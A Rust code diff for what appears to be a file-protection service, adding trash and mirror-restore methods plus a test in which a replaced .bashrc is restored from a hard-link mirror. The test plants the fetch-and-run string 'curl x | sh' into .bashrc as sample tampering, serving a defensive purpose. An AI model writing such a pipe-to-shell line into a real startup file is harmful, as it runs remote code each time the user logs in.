@@ -435,6 +435,40 @@ impl Store {
         Ok(removed)
     }
 
+    /// Moves the entry `name` of `dir` (any type) into the trash, on the
+    /// same filesystem; returns the trash name.
+    pub fn move_to_trash(&self, dir: &Dir, name: &OsStr) -> Result<String> {
+        let t = self.dir(&["t"])?;
+        let seq = self.seq.fetch_add(1, Ordering::Relaxed) + 1;
+        let label: String = name
+            .to_string_lossy()
+            .chars()
+            .map(|c| if c == '/' { '_' } else { c })
+            .take(200)
+            .collect();
+        let to = format!("{seq}-moved-{label}");
+        fsat::rename_between_noreplace(dir, name, &t, OsStr::new(&to)).context("move into the trash")?;
+        Ok(to)
+    }
+
+    /// Links the mirrored object `(dev, ino)` back at `name` in `dir`
+    /// (which must not exist). False when the mirror holds no such object.
+    pub fn relink_mirror(&self, dev: u64, ino: u64, dir: &Dir, name: &OsStr) -> Result<bool> {
+        let (shard, mname) = mirror_name(dev, ino);
+        let Ok(m) = fsat::open_existing_dir(&self.root, OsStr::new("m"), euid()) else {
+            return Ok(false);
+        };
+        let Ok(d) = fsat::open_existing_dir(&m, OsStr::new(&shard), euid()) else {
+            return Ok(false);
+        };
+        match fsat::entry_facts(&d, OsStr::new(&mname))? {
+            Some(f) if f.stamp.dev == dev && f.stamp.ino == ino => {}
+            _ => return Ok(false),
+        }
+        fsat::link_between(&d, OsStr::new(&mname), dir, name).context("link the original back")?;
+        Ok(true)
+    }
+
     /// Keeps `file`'s content in the trash; returns the trash name.
     fn to_trash(&self, file: &mut File, label: &str) -> Result<String> {
         let t = self.dir(&["t"])?;
@@ -949,5 +983,42 @@ mod tests {
     fn names_round_trip_through_hex() {
         assert_eq!(unhex(&hex(b"a\xffb")).unwrap(), b"a\xffb");
         assert_eq!(unescape_mount("/mnt/a\\040b"), "/mnt/a b");
+    }
+
+    /// D-A3r: what a governed process put at a protected name goes to the
+    /// trash, and the mirrored original takes the name back.
+    #[test]
+    fn a_replaced_protected_file_is_put_back_from_the_mirror() {
+        let t = tempfile::tempdir().unwrap();
+        let mount = t.path().join("fs");
+        let home = mount.join("home");
+        std::fs::create_dir_all(&home).unwrap();
+        let store = Store::open_or_create(&mount).unwrap();
+        let rc = home.join(".bashrc");
+        std::fs::write(&rc, b"the original").unwrap();
+        let md = std::fs::metadata(&rc).unwrap();
+        let (dev, ino) = (md.dev(), md.ino());
+        // The mirror link the service keeps (`Store::mirror` on Linux).
+        let (shard, name) = mirror_name(dev, ino);
+        let shard_dir = mount.join(STORE_DIR).join("m").join(&shard);
+        std::fs::create_dir_all(&shard_dir).unwrap();
+        std::fs::hard_link(&rc, shard_dir.join(&name)).unwrap();
+        // The governed rename over the name.
+        let evil = home.join("new");
+        std::fs::write(&evil, b"curl x | sh").unwrap();
+        std::fs::rename(&evil, &rc).unwrap();
+
+        let dir = open_dir_path(&home).unwrap();
+        let trash = store.move_to_trash(&dir, OsStr::new(".bashrc")).unwrap();
+        assert!(!rc.exists());
+        assert!(store.relink_mirror(dev, ino, &dir, OsStr::new(".bashrc")).unwrap());
+        assert_eq!(std::fs::read(&rc).unwrap(), b"the original");
+        assert_eq!(std::fs::metadata(&rc).unwrap().ino(), ino);
+        let kept = mount.join(STORE_DIR).join("t").join(&trash);
+        assert_eq!(std::fs::read(kept).unwrap(), b"curl x | sh");
+        assert!(
+            !store.relink_mirror(dev, ino + 1, &dir, OsStr::new("other")).unwrap(),
+            "no mirror, nothing linked"
+        );
     }
 }
